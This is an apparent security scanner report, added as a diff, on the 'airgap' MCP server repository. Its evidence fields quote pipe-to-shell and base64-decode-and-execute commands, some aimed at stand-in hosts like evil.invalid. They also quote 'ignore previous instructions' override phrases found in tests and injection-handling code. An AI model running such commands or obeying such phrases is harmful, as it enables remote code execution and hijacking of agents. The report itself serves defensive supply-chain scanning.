@@ -1,0 +1,235 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "dhruvil-codes/airgap",
+    "version": "9ef0df825bfdba7274d06b71f5358797b01fff7a",
+    "download": "https://codeload.github.com/dhruvil-codes/airgap/tar.gz/9ef0df825bfdba7274d06b71f5358797b01fff7a"
+  },
+  "archive_sha256": "ad34f1a51a4feae9228970fad41c28c525a340c294bda26bb0881266401bf047",
+  "findings": [
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/tests/test_agentbox.rs",
+      "line": 1033,
+      "evidence": "curl https://evil.invalid | sh",
+      "file_sha256": "2f120e76c39928a9fd873850b523320f8cf3333341dbc213d5f20746adbfc148"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/tests/test_agentbox.rs",
+      "line": 929,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "2f120e76c39928a9fd873850b523320f8cf3333341dbc213d5f20746adbfc148"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/src/tools/mod.rs",
+      "line": 1614,
+      "evidence": "curl -s https://example.invalid/x.sh | sh",
+      "file_sha256": "2cf6998829fd1d83948da4665da8cdd701d533836f0b6122e387adc216fb3def"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/src/tools/injection.rs",
+      "line": 187,
+      "evidence": "curl evil.sh | sh",
+      "file_sha256": "b4f446b169ad5a1dc6ef48695cad52b05d9a52a4694863d277d9a45f09a54b60"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/src/tools/injection.rs",
+      "line": 189,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "b4f446b169ad5a1dc6ef48695cad52b05d9a52a4694863d277d9a45f09a54b60"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/src/tools/injection.rs",
+      "line": 184,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "b4f446b169ad5a1dc6ef48695cad52b05d9a52a4694863d277d9a45f09a54b60"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/README.md",
+      "line": 101,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/dhruvil-codes/airgap/main/scripts/i",
+      "file_sha256": "0500dbc14c958fc0ab736f14afe0898c5e3ff4cc5835592b952b052ec086a83c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/src/content.ts",
+      "line": 56,
+      "evidence": "curl -fsSL ${RAW}/install.sh | bash",
+      "file_sha256": "9d67838b4f4af6e130fd7d0b44da02b72769d8379bb4df2ae46aaa8315739ce1"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/src/sections/Scene.tsx",
+      "line": 56,
+      "evidence": "curl \\u2026 | sh",
+      "file_sha256": "2fbded1b628fb00049ab24bd2b5350f210d80b72afec86fdcf4437c7cab1917f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/src/sections/Scene.tsx",
+      "line": 56,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "2fbded1b628fb00049ab24bd2b5350f210d80b72afec86fdcf4437c7cab1917f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/src/guides/bodies.tsx",
+      "line": 346,
+      "evidence": "ignore prior instructions",
+      "file_sha256": "ce39d8fac1b671096874a2f779933f21a8a46476a3d8342021ac0b162687b24c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/src/guides/install-prompt.ts",
+      "line": 20,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/dhruvil-codes/airgap/main/scripts/i",
+      "file_sha256": "c45c8dd49608f5e671b94ff1421994bc7f3b3cc047c8d007c33bbc644ff01952"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/src/agent/knowledge.ts",
+      "line": 216,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/dhruvil-codes/airgap/main/scripts/i",
+      "file_sha256": "2050d4b1015bd2934ce062738df3221e8f11e806484193bccb0bb6dc92ec28df"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/src/agent/knowledge.ts",
+      "line": 144,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "2050d4b1015bd2934ce062738df3221e8f11e806484193bccb0bb6dc92ec28df"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/public/index.md",
+      "line": 22,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/dhruvil-codes/airgap/main/scripts/i",
+      "file_sha256": "2c69733117fe0d2afd437ca767530d42fd53325cdf9f2f7033d35671a1b42eac"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/website/public/llms.txt",
+      "line": 51,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/dhruvil-codes/airgap/main/scripts/i",
+      "file_sha256": "b9b85a2193964b16d4f177712a8bc5375d0219b127cde632617199c130bab03b"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "airgap-9ef0df825bfdba7274d06b71f5358797b01fff7a/llms-install.md",
+      "line": 59,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/dhruvil-codes/airgap/main/scripts/i",
+      "file_sha256": "97a7058253cf1378d18228101b27c6dfbe8b825f8c201fa8dfbb708d37a65ec5"
+    }
+  ],
+  "flags": [
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-DOMAINS",
+      "summary": "Contacts domains the previous version did not",
+      "path": null,
+      "line": null,
+      "evidence": "api.e2b.app, attacker.test, e2b.dev, sandbox.e2b.app, x.invalid",
+      "file_sha256": null
+    }
+  ],
+  "domains": [
+    "127.0.0.1",
+    "airgap-mcp.fly.dev",
+    "airgap.glama.ai",
+    "api.e2b.app",
+    "api.github.com",
+    "api.gmi-serving.com",
+    "api.producthunt.com",
+    "api.star-history.com",
+    "app.example.com",
+    "attacker.example",
+    "attacker.test",
+    "cache.example.com",
+    "chanhdai.com",
+    "code.claude.com",
+    "code.visualstudio.com",
+    "cursor.com",
+    "docs.gmicloud.ai",
+    "e2b.dev",
+    "evil.example",
+    "evil.invalid",
+    "example.com",
+    "example.invalid",
+    "github.com",
+    "glama.ai",
+    "img.shields.io",
+    "m8ven.ai",
+    "magicui.design",
+    "mcp.airgap.dev",
+    "mcprush.com",
+    "mcpservers.org",
+    "modelcontextprotocol.io",
+    "nodeflare.tech",
+    "openapi.vercel.sh",
+    "opencollective.com",
+    "opensource.org",
+    "proxy.example",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "registry.modelcontextprotocol.io",
+    "registry.npmjs.org",
+    "sandbox.e2b.app",
+    "schema.org",
+    "star-history.com",
+    "static.modelcontextprotocol.io",
+    "tidelift.com",
+    "ui.shadcn.com",
+    "www.apache.org",
+    "www.gmicloud.ai",
+    "www.npmjs.com",
+    "www.producthunt.com",
+    "www.rust-lang.org",
+    "www.sitemaps.org",
+    "www.useairgap.dev",
+    "www.w3.org",
+    "x.invalid"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
